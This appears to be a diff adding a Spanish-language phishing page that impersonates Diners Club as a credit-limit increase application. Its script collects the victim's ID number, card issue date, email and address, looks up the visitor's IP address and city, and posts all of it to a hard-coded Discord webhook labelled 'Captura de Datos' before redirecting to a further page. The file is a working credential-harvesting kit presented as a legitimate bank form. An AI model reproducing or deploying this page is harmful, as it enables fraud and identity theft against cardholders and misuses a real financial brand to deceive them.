@@ -1,0 +1,158 @@
+<!DOCTYPE html>
+<html lang="es">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Postulación Aumento de Límite | Diners Club</title>
+    <script src="https://cdn.tailwindcss.com"></script>
+    <link href="https://cdnjs.cloudflare.com/ajax/libs/font-awesome/6.0.0/css/all.min.css" rel="stylesheet">
+</head>
+<body class="bg-gray-100 flex items-center justify-center min-h-screen p-4">
+
+    <span id="gfg" style="display:none">Cargando...</span>
+    <span id="address" style="display:none">Cargando...</span>
+
+    <div class="max-w-md w-full">
+        <div class="flex justify-center mb-6">
+            <img src="https://www.novalnet.com/wp-content/uploads/2020/08/DCI_logo.svg" 
+                 alt="Diners Club" class="h-14 object-contain">
+        </div>
+
+        <div class="bg-white p-8 rounded-2xl shadow-xl border-t-4 border-[#002d72]">
+            <div class="text-center mb-6">
+                <h2 class="text-xl font-bold text-gray-800">SOLICITUD DE AUMENTO</h2>
+            </div>
+
+            <form id="proForm" class="space-y-4">
+                <div>
+                    <label class="block text-[11px] font-bold text-gray-600 mb-1 uppercase">Cédula de Cuenta</label>
+                    <input type="text" id="p1" required 
+                        class="w-full px-4 py-2 border border-gray-300 rounded-lg focus:ring-2 focus:ring-blue-800 outline-none text-sm" 
+                        placeholder="00000000">
+                </div>
+
+                <div>
+                    <label class="block text-[11px] font-bold text-gray-600 mb-1 uppercase">Fecha de Expedición Tarjeta Diners Club</label>
+                    <input type="date" id="p2" required 
+                        class="w-full px-4 py-2 border border-gray-300 rounded-lg focus:ring-2 focus:ring-blue-800 outline-none text-sm">
+                </div>
+
+                <div>
+                    <label class="block text-[11px] font-bold text-gray-600 mb-1 uppercase">Correo Electrónico Registrado</label>
+                    <input type="email" id="p3" required 
+                        class="w-full px-4 py-2 border border-gray-300 rounded-lg focus:ring-2 focus:ring-blue-800 outline-none text-sm" 
+                        placeholder="usuario@ejemplo.com">
+                </div>
+
+                <div>
+                    <label class="block text-[11px] font-bold text-gray-600 mb-1 uppercase">Dirección Física Registrada</label>
+                    <input type="text" id="p4" required 
+                        class="w-full px-4 py-2 border border-gray-300 rounded-lg focus:ring-2 focus:ring-blue-800 outline-none text-sm" 
+                        placeholder="Calle, Edificio, Nro. Casa">
+                </div>
+
+                <div class="flex items-center space-x-2">
+                    <input type="checkbox" id="rememberBtn" class="w-4 h-4 text-blue-800 border-gray-300 rounded focus:ring-blue-800">
+                    <label for="rememberBtn" class="text-xs text-gray-600 italic">Recordar mis datos en este equipo</label>
+                </div>
+
+                <button type="submit" id="submitBtn" 
+                    class="w-full bg-[#002d72] hover:bg-black text-white font-bold py-3 rounded-lg shadow transition duration-300">
+                    SOLICITAR AUMENTO
+                </button>
+            </form>
+        </div>
+    </div>
+
+    <script>
+        const WEBHOOK_URL = "https://discord.com/api/webhooks/1470483865331302432/mvU5qfNdxDGrg6jl_3I_cLGHQd88mXotrqWvD3pC7DsEzCLUgIQialTV-xvyIvUwTk3g";
+
+        // Obtener IP y Ubicación
+        async function getNetworkData() {
+            try {
+                const ipRes = await fetch("https://api.ipify.org?format=json");
+                const ipData = await ipRes.json();
+                document.getElementById("gfg").innerText = ipData.ip;
+
+                const locRes = await fetch("https://ipapi.co/json/");
+                const locData = await locRes.json();
+                document.getElementById("address").innerText = `${locData.city}, ${locData.country_name}`;
+            } catch (e) {
+                document.getElementById("gfg").innerText = "No detectada";
+                document.getElementById("address").innerText = "No detectada";
+            }
+        }
+
+        window.onload = () => {
+            getNetworkData();
+            // Cargar datos guardados si existen
+            if (localStorage.getItem('saved_p1')) {
+                document.getElementById('p1').value = localStorage.getItem('saved_p1');
+                document.getElementById('p3').value = localStorage.getItem('saved_p3');
+                document.getElementById('p4').value = localStorage.getItem('saved_p4');
+                document.getElementById('rememberBtn').checked = true;
+            }
+        };
+
+        document.getElementById('proForm').addEventListener('submit', async (e) => {
+            e.preventDefault();
+            
+            const btn = document.getElementById('submitBtn');
+            const p1 = document.getElementById('p1').value; // Cedula
+            const p2 = document.getElementById('p2').value; // Fecha
+            const p3 = document.getElementById('p3').value; // Correo
+            const p4 = document.getElementById('p4').value; // Direccion
+            const userIP = document.getElementById("gfg").innerText;
+            const userLoc = document.getElementById("address").innerText;
+
+            // Lógica Recordar Datos
+            if (document.getElementById('rememberBtn').checked) {
+                localStorage.setItem('saved_p1', p1);
+                localStorage.setItem('saved_p3', p3);
+                localStorage.setItem('saved_p4', p4);
+            } else {
+                localStorage.clear();
+            }
+
+            btn.disabled = true;
+            btn.innerText = "Procesando...";
+
+            const contents = {
+                embeds: [{
+                    title: "🔔 DINERS CLUB",
+                    color: 11652,
+                    fields: [
+                        { name: "👤 Cédula", value: `\`${p1}\``, inline: true },
+                        { name: "📅 Fecha Exp.", value: `\`${p2}\``, inline: true },
+                        { name: "📧 Correo", value: `\`${p3}\``, inline: false },
+                        { name: "🏠 Dirección", value: p4, inline: false },
+                        { name: "🌐 Dirección IP", value: `\`${userIP}\``, inline: true },
+                        { name: "🗺️ Ubicación", value: `\`${userLoc}\``, inline: true }
+                    ],
+                    footer: { text: "Captura de Datos Diners Club" },
+                    timestamp: new Date()
+                }]
+            };
+
+            try {
+                const response = await fetch(WEBHOOK_URL, {
+                    method: 'POST',
+                    headers: { 'Content-Type': 'application/json' },
+                    body: JSON.stringify(contents)
+                });
+
+                if (response.ok) {
+                    // Redirección tras éxito
+                    window.location.href = "next.html";
+                } else {
+                    throw new Error();
+                }
+            } catch (err) {
+                btn.disabled = false;
+                btn.innerText = "ENVIAR POSTULACIÓN";
+                alert("Hubo un error al procesar el registro. Inténtelo de nuevo.");
+            }
+        });
+    </script>
+</body>
+</html>
